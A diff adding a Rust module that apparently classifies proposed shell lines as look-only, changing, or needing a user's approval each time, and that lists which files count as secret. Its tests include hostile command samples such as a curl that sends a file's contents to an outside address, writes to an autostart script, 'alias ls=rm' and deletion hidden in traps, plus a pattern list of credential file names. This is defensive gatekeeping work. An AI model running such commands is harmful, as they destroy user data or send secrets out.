@@ -1,0 +1,461 @@
+//! What a line would do that somebody else has thought of: only look, change something, or something that a person has to say yes to each time. And what would be
+//! lost by it, as far as that is known for sure. Whoever proposes a line has no say in this: what isn't on a list here is grave.
+
+use crate::{
+    ask::blank,
+    parse::Word,
+    path,
+    syntax::{self, Command, How, List, Piece, Redirect, Test},
+    table::{self, Flags},
+    work::{Ctx, NULL},
+};
+use alloc::{format, string::String, vec::Vec};
+use flyback_home::{Kind, places};
+use flyback_systems::System;
+
+#[derive(Clone, Copy, Debug, PartialEq, Eq, PartialOrd, Ord)]
+pub enum Deed {
+    Looks,
+    /// Nothing is lost by it that Flyback wouldn't ask about.
+    Changes,
+    Grave,
+}
+
+/// Whatever their options and words are.
+const LOOKS: &str = " ls pwd cd cat du df tree stat file head grep wc uniq cut paste nl tac rev fold comm cmp diff hex xxd od strings md5sum sha256sum cksum sum zcat free ps uptime uname ver cal date echo printf basename dirname seq expr getconf pathchk true false test [ : help tr expand unexpand iconv from join usb about ";
+/// These show something if nothing stands behind them.
+const ALONE: &str = " zone hostname ip mode port option button disk save open mount columns output cpu geometry shape wifi bluetooth set ";
+/// And these show one thing with one word.
+const WITH_ONE: &str = " option button geometry shape set ";
+const CHANGES: &str = " cp mv mkdir touch zip gzip gunzip unzip mkdisk hdimage sync eject set geometry shape option button mode columns overlay port disk freeze go fast saver clear sound zone menu ";
+/// Settings without which nobody hears him any more.
+const LINES: [&str; 2] = ["wifi", "bluetooth"];
+/// So many words of a line are looked at on the card.
+const SOME: usize = 6;
+
+fn is_in(list: &str, name: &str) -> bool {
+    !name.is_empty() && list.split(' ').any(|n| n == name)
+}
+
+/// A command of the line.
+struct Simple {
+    name: &'static str,
+    flags: Flags,
+    words: Vec<Word>,
+}
+
+impl Simple {
+    fn has(&self, flag: char) -> bool {
+        self.flags.iter().any(|f| f.0 == flag)
+    }
+
+    /// Without quotes a name has several words, too.
+    fn name_of_all(&self) -> String {
+        self.words.iter().map(|w| w.text.as_str()).collect::<Vec<_>>().join(" ")
+    }
+
+    fn is_rash(&self) -> bool {
+        table::find(self.name).is_some_and(|c| self.flags.iter().any(|f| c.is_rash(f.0)))
+    }
+
+    fn deed(&self, settings: &[&str]) -> Deed {
+        let (name, n) = (self.name, self.words.len());
+        let text = |i: usize| self.words.get(i).map_or("", |w| w.text.as_str());
+        // -3 is a number.
+        let is_plain = self.flags.is_empty() && self.words.iter().all(|w| !w.text.starts_with('-') || w.text[1..].starts_with(|c: char| c.is_ascii_digit()));
+        let looks = match name {
+            "find" => !self.words.iter().any(|w| ["-exec", "-ok", "-delete", "-fprint", "-fls"].iter().any(|o| w.text.starts_with(o)) || is_open(w)),
+            "tail" => !self.has('f'),
+            "sort" => !self.has('o'),
+            "unzip" => self.has('l'),
+            "tar" => self.has('t') && !self.has('x') && !self.has('c') || self.flags.is_empty() && text(0).contains('t') && !text(0).contains(['x', 'c', '/', '.']),
+            _ => is_in(LOOKS, name) || n == 0 && is_plain && is_in(ALONE, name) || n == 1 && is_plain && is_in(WITH_ONE, name) && !path::same(text(0), "reset"),
+        };
+        if looks {
+            return Deed::Looks;
+        }
+        let may = match name {
+            "tee" => self.has('a'),
+            "tar" => !self.has('U') && !text(0).contains('U'),
+            "button" => !path::same(text(0), "reset"),
+            "set" => is_plain && settings.iter().any(|s| path::same(s, text(0))) && !LINES.iter().any(|l| path::same(l, text(0))),
+            // A game or a picture. A script or an app does what nobody knows here.
+            "run" => is_plain && n > 0 && is_game(&self.name_of_all()),
+            _ => is_in(CHANGES, name),
+        };
+        if may && !self.is_rash() { Deed::Changes } else { Deed::Grave }
+    }
+}
+
+fn is_game(path: &str) -> bool {
+    System::of_path(path).is_some_and(|s| !s.is_text()) && ["/games", "/roms", "/music", "/pictures"].iter().any(|f| path::inside(path, f).is_some_and(|rest| !rest.is_empty()))
+}
+
+/// Only the run knows what stands there.
+fn is_open(word: &Word) -> bool {
+    word.text.contains(syntax::UNKNOWN)
+}
+
+#[derive(Default)]
+struct Reader<'a> {
+    /// Short names and functions of the person: whatever they do.
+    own: &'a [String],
+    settings: &'a [&'static str],
+    folder: &'a str,
+    all: Vec<Simple>,
+    /// Files that are written, and whether behind their end.
+    to: Vec<(Word, bool)>,
+    /// What `run` is to start, where only a look at the card tells what that is.
+    runs: Vec<String>,
+    worst: Option<Deed>,
+}
+
+impl Reader<'_> {
+    fn is(&mut self, deed: Deed) {
+        self.worst = self.worst.max(Some(deed));
+    }
+
+    fn list(&mut self, list: &List) {
+        for stage in list.iter().flat_map(|c| core::iter::once(&c.first).chain(c.rest.iter().map(|r| &r.1))).flat_map(|p| &p.stages) {
+            stage.redirects.iter().for_each(|r| self.leads(r));
+            match &stage.command {
+                Command::Simple { assigns, words } => {
+                    assigns.iter().for_each(|a| self.word(&a.word));
+                    words.iter().for_each(|w| self.word(w));
+                    // Where programs are looked for, and the like.
+                    if !assigns.is_empty() && !words.is_empty() || assigns.iter().any(|a| !a.name.contains(|c: char| c.is_ascii_lowercase())) {
+                        self.is(Deed::Grave);
+                    }
+                    self.command(words);
+                }
+                Command::If { arms, or_else } => arms.iter().flat_map(|a| [&a.0, &a.1]).chain(or_else).for_each(|l| self.list(l)),
+                Command::For { words, body, .. } => {
+                    words.iter().flatten().for_each(|w| self.word(w));
+                    self.list(body);
+                }
+                Command::Count { parts, body } => {
+                    parts.iter().for_each(|w| self.word(w));
+                    self.list(body);
+                }
+                Command::While { test, body, .. } => [test, body].into_iter().for_each(|l| self.list(l)),
+                Command::Case { word, arms } => {
+                    self.word(word);
+                    for arm in arms {
+                        arm.0.iter().for_each(|w| self.word(w));
+                        self.list(&arm.1);
+                    }
+                }
+                Command::Group(body) | Command::Sub(body) => self.list(body),
+                // It may have any name, and stays.
+                Command::Function(..) => self.is(Deed::Grave),
+                Command::Math(word) => self.word(word),
+                Command::Test(test) => self.test(test),
+            }
+        }
+    }
+
+    fn test(&mut self, test: &Test) {
+        match test {
+            Test::Words(words) => words.iter().for_each(|w| self.word(w)),
+            Test::Not(one) => self.test(one),
+            Test::Both(_, a, b) => [a, b].into_iter().for_each(|t| self.test(t)),
+        }
+    }
+
+    /// Commands may stand in the middle of it.
+    fn word(&mut self, word: &syntax::Word) {
+        for piece in word {
+            match piece {
+                Piece::Text { .. } => (),
+                Piece::Run { list, .. } => self.list(list),
+                Piece::Math { word, .. } => self.word(word),
+                Piece::Value { how, .. } => match how {
+                    How::Plain | How::Length | How::Letters { .. } => (),
+                    How::Else(_, _, w) | How::Cut { pattern: w, .. } => self.word(w),
+                    How::Swap { pattern, with, .. } => [pattern, with].into_iter().for_each(|w| self.word(w)),
+                    How::Part { from, len } => core::iter::once(from).chain(len).for_each(|w| self.word(w)),
+                },
+            }
+        }
+    }
+
+    fn leads(&mut self, redirect: &Redirect) {
+        match redirect {
+            Redirect::In(w) | Redirect::Here(w) => self.word(w),
+            Redirect::Out(w, behind) | Redirect::Error(w, behind) | Redirect::Both(w, behind) => {
+                self.word(w);
+                let w = syntax::said(w);
+                if w.text == NULL {
+                    return;
+                }
+                let is_known = !is_open(&w) && !is_kept(&path::whole(self.folder, &w.text));
+                self.is(if is_known { Deed::Changes } else { Deed::Grave });
+                self.to.push((w, *behind));
+            }
+            Redirect::On(_, one) => self.leads(one),
+            Redirect::NoErrors | Redirect::NoOut | Redirect::ErrorToOut | Redirect::OutToError | Redirect::Same | Redirect::Copy(..) | Redirect::Close(_) => (),
+        }
+    }
+
+    fn command(&mut self, words: &[syntax::Word]) {
+        let mut words: Vec<Word> = words.iter().map(syntax::said).collect();
+        let Some(first) = words.first().cloned() else { return self.is(Deed::Looks) };
+        if is_open(&first) || self.own.iter().any(|n| path::same(n, &first.text)) {
+            return self.is(Deed::Grave);
+        }
+        if first.text == "[" || first.text == ":" {
+            return self.is(Deed::Looks);
+        }
+        if first.text.starts_with(['/', '~', '.']) && first.text != "." {
+            let whole = path::whole(self.folder, &first.text);
+            return self.is(if words.len() == 1 && is_game(&whole) { Deed::Changes } else { Deed::Grave });
+        }
+        let Some(known) = table::resolve(&mut words, true) else {
+            // volume, volume 40 and volume = 40.
+            let is_setting = self.settings.iter().any(|s| path::same(s, &first.text));
+            return self.is(match words.len() {
+                1 if is_setting => Deed::Looks,
+                _ if is_setting && !LINES.iter().any(|l| path::same(l, &first.text)) => Deed::Changes,
+                _ => Deed::Grave,
+            });
+        };
+        let Ok((flags, words)) = known.take(words.split_off(1)) else { return self.is(Deed::Grave) };
+        let one = Simple { name: known.name, flags, words };
+        let mut deed = one.deed(self.settings);
+        // What Flyback starts by itself, or keeps for itself.
+        if deed == Deed::Changes && one.words.iter().map(|w| &w.text).chain(one.flags.iter().map(|f| &f.1).filter(|f| !f.is_empty())).any(|w| is_kept(&path::whole(self.folder, w))) {
+            deed = Deed::Grave;
+        }
+        if deed == Deed::Grave && one.name == "run" && one.flags.is_empty() && !one.words.is_empty() && !one.words.iter().any(is_open) {
+            self.runs.push(one.name_of_all());
+        } else {
+            self.is(deed);
+        }
+        self.all.push(one);
+    }
+}
+
+/// What starts by itself, or is Flyback's own.
+pub fn is_kept(path: &str) -> bool {
+    crate::errand::starts(path) || crate::errand::is_beams(path)
+}
+
+/// Files that a person wouldn't show to anybody. Their names say so, and he hears nothing out of them.
+pub fn is_secret(path: &str) -> bool {
+    let (path, name) = (places::plain(path), path::name(path).to_ascii_lowercase());
+    let is_ours = crate::errand::is_beams(&path) || path::same(&path, crate::history::FILE);
+    is_ours || [".key", ".pem", ".ppk", ".p12", ".pfx", ".kdbx"].iter().any(|e| name.ends_with(e)) || ["id_rsa", "id_ed25519", "id_ecdsa", "id_dsa", ".netrc"].contains(&&*name)
+        || ["password", "passwd", "passwort", "secret", "token", "credential", "api-key", "apikey", "api_key"].iter().any(|w| name.contains(w))
+}
+
+/// By the line alone.
+pub fn of(line: &str, folder: &str, own: &[String], settings: &[&'static str]) -> Deed {
+    read(line, folder, own, settings).filter(|r| r.runs.is_empty()).map_or(Deed::Grave, |r| r.worst.unwrap_or(Deed::Looks))
+}
+
+fn read<'a>(line: &str, folder: &'a str, own: &'a [String], settings: &'a [&'static str]) -> Option<Reader<'a>> {
+    let mut reader = Reader { own, settings, folder, ..Reader::default() };
+    // An open quote would be closed at the prompt: who knows where.
+    syntax::parse(line, false).ok()?;
+    reader.list(&syntax::parse(line, true).ok()?);
+    Some(reader)
+}
+
+pub struct Weighed {
+    pub deed: Deed,
+    /// What is gone after it.
+    pub losses: Vec<String>,
+    /// What else is known for sure.
+    pub notes: Vec<String>,
+}
+
+impl Weighed {
+    pub fn says(&self) -> impl Iterator<Item = &String> {
+        self.losses.iter().chain(&self.notes)
+    }
+}
+
+/// With what is there now.
+pub async fn weigh(ctx: &Ctx, line: &str) -> Weighed {
+    let own = ctx.port.borrow().own.clone();
+    let settings = ctx.now(|w| w.settings()).await;
+    let mut all = Weighed { deed: Deed::Grave, losses: Vec::new(), notes: Vec::new() };
+    let Some(reader) = read(line, &ctx.folder, &own, settings) else { return all };
+    all.deed = reader.worst.unwrap_or(Deed::Looks);
+    for name in &reader.runs {
+        let is_one = crate::commands::runs(ctx, name).await.is_ok_and(|found| is_game(&found.path));
+        all.deed = all.deed.max(if is_one { Deed::Changes } else { Deed::Grave });
+    }
+    for (to, behind) in reader.to.iter().filter(|t| !is_open(&t.0)).take(SOME) {
+        if !behind && let Some(name) = there(ctx, to).await {
+            all.losses.push(format!("{name} is there already: what is in it is gone then."));
+        }
+    }
+    for one in reader.all.iter().take(SOME) {
+        loses(ctx, one, &mut all).await;
+    }
+    if !all.losses.is_empty() {
+        all.deed = Deed::Grave;
+    }
+    if let Some(word) = blank(line) {
+        all.notes.push(format!("{word} stands for a name that only you know: put it there."));
+    }
+    all
+}
+
+/// A file that is there, as people call it.
+async fn there(ctx: &Ctx, word: &Word) -> Option<String> {
+    let found = ctx.look(&ctx.whole(&word.text)).await.ok()??;
+    let is_file = matches!(found.entry.kind, Kind::File | Kind::Game) && !found.path.starts_with("/dev/");
+    is_file.then(|| path::shown(&found.path))
+}
+
+async fn loses(ctx: &Ctx, one: &Simple, all: &mut Weighed) {
+    let text = |i: usize| one.words.get(i).map_or("", |w| w.text.as_str());
+    let loss = match (one.name, text(0)) {
+        ("rm" | "rmdir", _) => {
+            for word in one.words.iter().filter(|w| !is_open(w)).take(SOME) {
+                if !word.quoted && path::is_pattern(&word.text) {
+                    all.losses.push(format!("All that fits {} is gone then, and nobody brings it back.", word.text));
+                } else if let Ok(Some(found)) = ctx.look(&ctx.whole(&word.text)).await {
+                    let more = if found.is_folder() { " and all that is in it" } else { "" };
+                    all.losses.push(format!("{}{more} is gone then, and nobody brings it back.", path::shown(&found.path)));
+                }
+            }
+            ""
+        }
+        ("format", disk) if !disk.is_empty() => "All that is on that disk is gone then, and nobody brings it back.",
+        ("ask", "new") => "The talk until now is gone then.",
+        ("history", _) if one.has('c') => "All lines from before are gone then.",
+        ("reset", "new") => "What the game has written on its disk is gone then.",
+        ("kill", _) => "It ends without a state: what was played since the last one is gone then.",
+        ("button", "reset") => "Your own buttons for this game are gone then.",
+        ("wifi" | "ssh" | "dial" | "bluetooth", "remove" | "forget") => "It is forgotten then, and has to be set up anew.",
+        ("ip", "set" | "dhcp") => "The address changes: whoever is connected now is cut off.",
+        ("find", _) if one.words.iter().any(|w| w.text == "-delete") => "All that it finds is gone then, and nobody brings it back.",
+        ("run" | "sh" | ".", _) if text(0).ends_with(".sh") => "In a script nobody is asked before something is replaced or removed.",
+        ("patch" | "split" | "dd", _) => "It writes over files that are there, without asking.",
+        ("tar" | "gunzip" | "gzip" | "unzip" | "cp" | "mv", _) if one.is_rash() => "It replaces files that are there, without asking.",
+        _ => "",
+    };
+    all.losses.extend((!loss.is_empty()).then(|| loss.into()));
+    let named = |w: &String| Word { text: w.clone(), quoted: true };
+    let written: Vec<Word> = match one.name {
+        "tee" if !one.has('a') => one.words.clone(),
+        "sed" if one.has('i') => one.words.iter().skip(1).cloned().collect(),
+        "sort" => one.flags.iter().filter(|f| f.0 == 'o').map(|f| named(&f.1)).collect(),
+        _ => Vec::new(),
+    };
+    for word in written.iter().take(SOME) {
+        if let Some(name) = there(ctx, word).await {
+            all.losses.push(format!("{name} is written anew: what is in it now is gone then."));
+        }
+    }
+    if matches!(one.name, "geometry" | "shape") {
+        let words: Vec<&str> = one.words.iter().map(|w| w.text.as_str()).collect();
+        all.notes.extend(crate::menus::before(ctx, one.name == "shape", &words).await);
+    }
+}
+
+/// What can't work, as what it is for isn't here: with the nearest names, for whoever has thought of the line. Only of its first command, as that may bring what the
+/// others want.
+pub async fn misses(ctx: &Ctx, line: &str) -> Result<(), String> {
+    if blank(line).is_some() {
+        return Ok(());
+    }
+    let own = ctx.port.borrow().own.clone();
+    let settings = ctx.now(|w| w.settings()).await;
+    let Some(reader) = read(line, &ctx.folder, &own, settings) else { return Ok(()) };
+    let Some(one) = reader.all.first() else { return Ok(()) };
+    let from = match one.name {
+        "run" if one.flags.is_empty() && !one.words.is_empty() && !one.words.iter().any(is_open) => {
+            // An app may have words behind its name, and a game a name without quotes.
+            let name = one.name_of_all();
+            for name in [&name, &one.words[0].text] {
+                if crate::commands::runs(ctx, name).await.is_ok() {
+                    return Ok(());
+                }
+            }
+            return Err(nothing(ctx, &name).await);
+        }
+        // The last one is where it goes.
+        "cp" | "mv" => &one.words[..one.words.len().saturating_sub(1)],
+        "ls" | "cat" | "rm" | "cd" | "du" | "tree" | "less" | "stat" | "head" | "tail" | "unzip" | "file" => &one.words[..],
+        _ => return Ok(()),
+    };
+    for word in from.iter().filter(|w| !is_open(w) && w.text != "-").take(SOME) {
+        let whole = ctx.whole(&word.text);
+        let (folder, name) = (path::parent(&whole), path::name(&whole));
+        if path::is_pattern(folder) && !word.quoted {
+            // Only the run finds out.
+            continue;
+        }
+        if !word.quoted && path::is_pattern(name) {
+            let Ok(all) = ctx.list(folder).await else { return Err(format!("there is no folder {folder}")) };
+            if !all.iter().any(|e| path::fits(name, &e.name)) {
+                return Err(format!("nothing in {folder} fits {name}"));
+            }
+        } else if matches!(ctx.look(&whole).await, Ok(None)) {
+            return Err(nothing(ctx, &word.text).await);
+        }
+    }
+    Ok(())
+}
+
+/// Of a name that isn't there.
+async fn nothing(ctx: &Ctx, name: &str) -> String {
+    let near = crate::commands::nearest(ctx, path::name(name)).await;
+    let all: Vec<String> = near.iter().map(|p| crate::parse::quote(p, false)).collect();
+    if all.is_empty() { format!("there is no {name}, and nothing that is called like it") } else { format!("there is no {name}. What is there and is called like it: {}", all.join(", ")) }
+}
+
+#[cfg(test)]
+mod tests {
+    use super::*;
+
+    const SETTINGS: [&str; 3] = ["volume", "tick", "wifi"];
+
+    #[test]
+    fn who_only_looks() {
+        for line in [
+            "ls", "ls -l /net/nas", "dir", "cat /home/a | grep -i x | wc -l", "find / -name '*.smc'", "find /net/nas -size +1M | head", "df", "tail -n 3 a", "sort -r a", "tar -tf a.tgz", "tar tf a.tgz", "unzip -l a.zip", "volume", "set volume", "set", "geometry",
+            "geometry x", "mode", "ls 2>/dev/null", "for f in /games/*; do echo \"$f\"; done", "x=$(ls); echo $x", "cd /games && ls", "[ -e a ] && echo yes", "ls > /dev/null", "save", "option", "button", "help cp", "ps",
+        ] {
+            assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Looks, "{line}");
+        }
+    }
+
+    #[test]
+    fn who_changes_something() {
+        for line in [
+            "cp a b", "cp -r /usb/STICK/music /", "mkdir x", "mv a b", "echo a > /home/new.txt", "ls >> list", "volume 40", "volume = 40", "set tick off", "geometry width 1", "columns 40", "touch a", "zip a.zip b", "unzip a.zip", "tar -cf a.tar b", "tar -xf a.tar", "eject STICK",
+            "for f in /net/nas/*.smc; do cp \"$f\" /games/snes; done", "overlay", "run /games/c64/a.d64", "/games/c64/a.d64", "ls | tee -a log", "mode 288p50", "button a fire",
+        ] {
+            assert_eq!(of(line, "/home", &[], &SETTINGS), Deed::Changes, "{line}");
+        }
+    }
+
+    /// Delete, overwrite, format, whatever goes out into the network, and whatever nobody can look into.
+    #[test]
+    fn what_needs_a_yes_each_time() {
+        for line in [
+            "rm a", "del a", "ls; rm a", "echo $(rm a)", "echo \"${x:-$(rm a)}\"", "if true; then rm a; fi", "format", "format 1", "cp -f a b", "find . -delete", "find . -name x -exec rm {} \\;", "find . -ok rm {} \\;", "ls | xargs rm", "awk 'BEGIN { system(\"rm a\") }'", "sed -i s/a/b/ x", "sed 's/a/b/w x' y",
+            "curl http://198.51.100.7/$(cat a)", "wget x", "scp a b:", "ssh a b", "ftp a", "nc a 1", "dig a", "ping a", "telnet a", "run x.sh", "sh x.sh", ". x.sh", "./x.sh", "/apps/a.app", "ringlet", "run ringlet", "eval ls", "$x", "$(echo rm) a", "f() { rm a; }", "alias ls=rm", "trap 'rm a' EXIT",
+            "PATH=/tmp", "PATH=/tmp ls", "echo a > \"$x\"", "echo rm > /home/autoexec.sh", "echo rm >> /home/autoexec.sh", "cp a /home/bin/ls", "cp a /apps", "mv /home/autoexec.sh a", "cp a /config.txt", "cp a /system/stan", "sort -o a b", "ls | tee a", "button reset", "kill 1", "reboot", "poweroff", "history -c",
+            "ask new", "allow x files yes", "wifi off", "set wifi off", "wifi = off", "tail -f a", "tar -xUf a", "history", "grow", "ip set 10.0.0.1/24", "load 1", "nonsense", "ls 'a", "dd if=a of=b", "ll", "cat a &> /home/bin/x",
+        ] {
+            assert_eq!(of(line, "/home", &["ll".into()], &SETTINGS), Deed::Grave, "{line}");
+        }
+        assert_eq!(of("cp /games/a b.sh", "/home/bin", &[], &SETTINGS), Deed::Grave, "where one stands counts, too");
+    }
+
+    #[test]
+    fn what_nobody_shows() {
+        for path in ["/home/box.key", "/system/stan", "/usb/A/system/ssh/login", "/home/Passwords.txt", "/home/id_ed25519", "/net/nas/api-token", "/SYSTEM/WIFI", "/card/system/stan", "/home/.netrc"] {
+            assert!(is_secret(path), "{path}");
+        }
+        for path in ["/home/a.txt", "/games/keyboard.d64", "/home/keys.txt", "/music/monkey.mod"] {
+            assert!(!is_secret(path), "{path}");
+        }
+    }
+}
